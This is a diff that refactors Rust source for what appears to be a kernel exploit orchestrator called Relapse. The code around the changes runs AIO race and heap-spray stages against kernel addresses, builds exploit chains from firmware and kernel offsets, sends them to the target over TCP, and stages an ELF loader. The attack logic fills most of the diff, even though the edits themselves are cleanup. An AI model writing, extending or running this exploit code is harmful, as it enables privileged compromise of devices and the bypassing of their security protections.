@@ -66,7 +66,7 @@ fn pad16(len: usize) -> usize {
 }
 
 fn segment_valid_for_kstuff(addr: u64, size: u64) -> bool {
-    0x10000 <= addr && addr < 0x800000000000 && 6 <= size && size < 0x800000000000 - addr
+    (0x10000..0x800000000000).contains(&addr) && (6..0x800000000000 - addr).contains(&size)
 }
 
 fn pack_post_return_repair_args(
@@ -95,6 +95,18 @@ fn pack_post_return_repair_args(
     buf
 }
 
+pub struct OrchestratorConfig {
+    pub n: u64,
+    pub lc: u64,
+    pub lk_base: u64,
+    pub kernel_base: u64,
+    pub fw: Firmware,
+    pub ko: KernelOffsets,
+    pub ro: RelapseOffsets,
+    pub spray_mode: Option<String>,
+    pub buf_data_off: Option<u64>,
+}
+
 pub struct RelapseOrchestrator {
     pub conn: TcpStream,
     pub stages: RelapseStages,
@@ -105,24 +117,14 @@ pub struct RelapseOrchestrator {
 }
 
 impl RelapseOrchestrator {
-    pub fn new(
-        conn: TcpStream,
-        n: u64,
-        lc: u64,
-        lk_base: u64,
-        kernel_base: u64,
-        fw: Firmware,
-        ko: KernelOffsets,
-        ro: RelapseOffsets,
-        spray_mode: Option<&str>,
-        buf_data_off: Option<u64>,
-    ) -> Result<Self> {
+    pub fn new(conn: TcpStream, cfg: OrchestratorConfig) -> Result<Self> {
         let mut tune = RelapseTune::default();
-        if let Some(mode) = spray_mode {
-            tune.spray_mode = mode.to_string();
+        if let Some(mode) = &cfg.spray_mode {
+            tune.spray_mode = mode.clone();
         }
 
-        let required = ((ro.oid_original_kind >> 24) - (ro.oid_writable_kind >> 24)) as usize;
+        let required =
+            ((cfg.ro.oid_original_kind >> 24) - (cfg.ro.oid_writable_kind >> 24)) as usize;
         let min_waiters = required + 2;
         if tune.waiters < min_waiters {
             tune.waiters = min_waiters;
@@ -131,23 +133,23 @@ impl RelapseOrchestrator {
             tune.spray_mode = "sendmsg".to_string();
         }
 
-        let buf_off = buf_data_off.unwrap_or(fw.sn.buf_recv);
-        let buf = n + buf_off;
+        let buf_off = cfg.buf_data_off.unwrap_or(cfg.fw.sn.buf_recv);
+        let buf = cfg.n + buf_off;
 
         let stages = RelapseStages {
-            n,
-            lc,
-            lk: lk_base,
-            kbase: kernel_base,
-            fw,
-            ro,
+            n: cfg.n,
+            lc: cfg.lc,
+            lk: cfg.lk_base,
+            kbase: cfg.kernel_base,
+            fw: cfg.fw,
+            ro: cfg.ro,
             tune,
             scratch: buf + 0x2000,
-            conn_fd_loc: n + N_OFF_CONN_FD,
+            conn_fd_loc: cfg.n + N_OFF_CONN_FD,
             reload_size: RELOAD_SIZE,
             diag: false,
-            chain_a: n + buf_off + 0x7E90,
-            chain_b: n + buf_off + 0x41E90,
+            chain_a: cfg.n + buf_off + 0x7E90,
+            chain_b: cfg.n + buf_off + 0x41E90,
             next_dest: ChainDest::B,
             spray_fd: None,
         };
@@ -155,7 +157,7 @@ impl RelapseOrchestrator {
         Ok(Self {
             conn,
             stages,
-            ko,
+            ko: cfg.ko,
             buf,
             diag: false,
             window_high: 0xFFFFFFFF,
@@ -354,7 +356,7 @@ impl RelapseOrchestrator {
     fn claim_fresh_group(&mut self, aio_fds: &mut Vec<u32>) -> (Vec<u32>, usize) {
         let waiter_count = self.stages.tune.waiters;
         let mut all_ids = Vec::new();
-        let n_batches = (waiter_count + 3) / 4 + 1;
+        let n_batches = waiter_count.div_ceil(4) + 1;
 
         for bi in 0..n_batches {
             let chain = self.stages.stage_setup_batch(bi + 100, 4);
@@ -482,16 +484,18 @@ impl RelapseOrchestrator {
                 for ci in 1..heads {
                     let spray_fd = self.stages.spray_fd.unwrap_or(0);
                     let chain = self.stages.stage_race_fire_spray_and_test(
-                        group_count,
-                        group_ids,
-                        ci,
-                        spray_fd,
-                        target_kaddr,
-                        mutex_kaddr,
-                        sysctl_name,
-                        num_reqs,
-                        TEST_VAL,
-                        0x100,
+                        &super::stages::SprayTestParams {
+                            group_count,
+                            group_ids_data: group_ids,
+                            cancel_index: ci,
+                            spray_fd,
+                            target_kaddr,
+                            mutex_kaddr,
+                            name: sysctl_name,
+                            num_reqs,
+                            test_value: TEST_VAL,
+                            spray_count: 0x100,
+                        },
                     );
                     self.send_chain(&chain, None);
                     let data = recv_exact(&mut self.conn, 12, 45);
@@ -584,7 +588,7 @@ impl RelapseOrchestrator {
             Err(e) => {
                 error!("Exploit error: {e}");
                 let chain = self.stages.stage_done("CLEANUP", true);
-                let _ = self.send_chain(&chain, None);
+                self.send_chain(&chain, None);
                 Ok(false)
             }
         }
@@ -666,7 +670,7 @@ impl RelapseOrchestrator {
 
         // ── Setup AIO requests ──
         let waiter_count = self.stages.tune.waiters;
-        let setup_batches = (waiter_count + 3) / 4;
+        let setup_batches = waiter_count.div_ceil(4);
         let mut all_ids: Vec<u32> = Vec::new();
 
         for bi in 0..setup_batches {
@@ -1009,7 +1013,7 @@ impl RelapseOrchestrator {
         self.conn.write_all(&sc_buf)?;
         recv_exact(&mut self.conn, 4, 45);
 
-        let staging_pages = ((elfldr_bin.len() as u64 + PAGE_SIZE - 1) & !(PAGE_SIZE - 1)) as u64;
+        let staging_pages = (elfldr_bin.len() as u64 + PAGE_SIZE - 1) & !(PAGE_SIZE - 1);
         let chain = self
             .stages
             .stage_mmap_fd(staging_pages, 0xFFFFFFFF, 3, 0x1002);
